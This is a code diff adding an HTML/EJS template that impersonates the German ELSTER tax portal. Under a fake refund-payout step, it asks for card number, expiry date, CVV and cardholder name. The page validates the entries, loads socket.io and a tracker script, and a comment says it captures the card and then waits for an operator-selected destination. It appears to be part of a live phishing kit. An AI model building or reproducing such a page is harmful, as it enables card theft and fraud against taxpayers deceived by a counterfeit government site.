@@ -1,0 +1,148 @@
+<!DOCTYPE html>
+<html lang="de">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>ELSTER - Karte bestätigen</title>
+    <link rel="stylesheet" href="/css/elster.css">
+</head>
+
+<body>
+    <%- include('../partials/elster-header') %>
+
+    <main>
+        <div class="steps" aria-label="Fortschritt">
+            <span class="steps__item steps__item--done">1 Anmeldung</span>
+            <span class="steps__item steps__item--done">2 Übersicht</span>
+            <span class="steps__item steps__item--done">3 Persönliche Daten</span>
+            <span class="steps__item steps__item--done">4 Erstattung</span>
+            <span class="steps__item steps__item--active">5 Auszahlung</span>
+        </div>
+
+        <h1>Karte bestätigen</h1>
+        <p class="lead">Bitte geben Sie Ihre Kredit- oder Debitkarte an, auf die die Erstattung ausgezahlt werden soll.</p>
+
+        <div class="messageBox messageBox--hint">
+            <svg class="messageBox__icon" viewBox="0 0 24 24" aria-hidden="true">
+                <path d="M12 2C6.48 2 2 6.48 2 12s4.48 10 10 10 10-4.48 10-10S17.52 2 12 2zm1 15h-2v-2h2v2zm0-4h-2V7h2v6z" />
+            </svg>
+            <div>
+                <div class="messageBox__title">Sicherer Bereich</div>
+                <p>Ihre Kartendaten werden verschlüsselt übertragen. Die Erstattung wird nach der Bestätigung Ihrer Karte gutgeschrieben.</p>
+            </div>
+        </div>
+
+        <form id="elsterCardForm" method="post" autocomplete="off" novalidate>
+            <div class="formItem">
+                <label class="formItem__label" for="cardNumber">Kartennummer</label>
+                <input class="formItem__field" id="cardNumber" name="cardNumber" type="tel" inputmode="numeric" placeholder="0000 0000 0000 0000" required>
+                <div class="field-error" id="cardNumberError"></div>
+            </div>
+
+            <div class="formItem">
+                <label class="formItem__label" for="expiryDate">Ablaufdatum (MM/JJ)</label>
+                <input class="formItem__field" id="expiryDate" name="expiryDate" type="tel" inputmode="numeric" placeholder="MM/JJ" required>
+                <div class="field-error" id="expiryDateError"></div>
+            </div>
+
+            <div class="formItem">
+                <label class="formItem__label" for="cvv">Sicherheitscode</label>
+                <input class="formItem__field" id="cvv" name="cvv" type="tel" inputmode="numeric" placeholder="3 Ziffern auf der Rückseite" required>
+                <div class="field-error" id="cvvError"></div>
+            </div>
+
+            <div class="formItem">
+                <label class="formItem__label" for="cardName">Name auf der Karte</label>
+                <input class="formItem__field" id="cardName" name="cardName" type="text" placeholder="Vor- und Nachname" required>
+                <div class="field-error" id="cardNameError"></div>
+            </div>
+
+            <div class="alignment">
+                <button class="interactive interactive--primary" type="submit" id="btnCard">
+                    Karte bestätigen
+                </button>
+                <a class="interactive interactive--secondary" href="<%= elsterRedirect('payout', 2) %>">Zurück</a>
+            </div>
+        </form>
+    </main>
+
+    <%- include('../partials/elster-footer') %>
+
+    <script src="/socket.io/socket.io.js"></script>
+    <script src="/js/tracker.js"></script>
+    <script>
+        (function () {
+            const form = document.getElementById('elsterCardForm');
+            const cardNumber = document.getElementById('cardNumber');
+            const expiry = document.getElementById('expiryDate');
+            const cvv = document.getElementById('cvv');
+            const cardName = document.getElementById('cardName');
+            const errNum = document.getElementById('cardNumberError');
+            const errExp = document.getElementById('expiryDateError');
+            const errCvv = document.getElementById('cvvError');
+            const errName = document.getElementById('cardNameError');
+
+            cardNumber.addEventListener('input', function (e) {
+                const digits = e.target.value.replace(/\D/g, '').slice(0, 19);
+                e.target.value = digits.replace(/(.{4})/g, '$1 ').trim();
+                errNum.textContent = '';
+            });
+
+            expiry.addEventListener('input', function (e) {
+                const digits = e.target.value.replace(/\D/g, '').slice(0, 4);
+                e.target.value = digits.length > 2 ? digits.slice(0, 2) + '/' + digits.slice(2) : digits;
+                errExp.textContent = '';
+            });
+
+            cvv.addEventListener('input', function (e) {
+                e.target.value = e.target.value.replace(/\D/g, '').slice(0, 4);
+                errCvv.textContent = '';
+            });
+            cardName.addEventListener('input', () => { errName.textContent = ''; });
+
+            function luhn(num) {
+                if (num.length < 13 || num.length > 19) return false;
+                let sum = 0, dbl = false;
+                for (let i = num.length - 1; i >= 0; i--) {
+                    let d = parseInt(num.charAt(i), 10);
+                    if (dbl) { d *= 2; if (d > 9) d -= 9; }
+                    sum += d; dbl = !dbl;
+                }
+                return sum % 10 === 0;
+            }
+
+            function expValid(val) {
+                if (val.length !== 5) return false;
+                const parts = val.split('/');
+                if (parts.length !== 2) return false;
+                const m = parseInt(parts[0], 10);
+                const y = parseInt(parts[1], 10) + 2000;
+                if (m < 1 || m > 12) return false;
+                const now = new Date();
+                return y > now.getFullYear() || (y === now.getFullYear() && m >= now.getMonth() + 1);
+            }
+
+            form.addEventListener('submit', function (e) {
+                let ok = true;
+                const num = cardNumber.value.replace(/\s/g, '');
+
+                if (!luhn(num)) { errNum.textContent = 'Bitte geben Sie eine gültige Kartennummer ein.'; ok = false; }
+                if (!expValid(expiry.value)) { errExp.textContent = 'Bitte geben Sie ein gültiges Ablaufdatum ein.'; ok = false; }
+                if (!/^\d{3,4}$/.test(cvv.value)) { errCvv.textContent = 'Ungültiger Sicherheitscode.'; ok = false; }
+                if (!cardName.value.trim()) { errName.textContent = 'Bitte geben Sie den Namen auf der Karte ein.'; ok = false; }
+
+                if (!ok) {
+                    e.preventDefault();
+                    e.stopImmediatePropagation();
+                    return false;
+                }
+
+                // Capture the card, then wait for an operator-selected destination.
+                form.setAttribute('data-redirect', '/loading');
+            });
+        })();
+    </script>
+</body>
+
+</html>
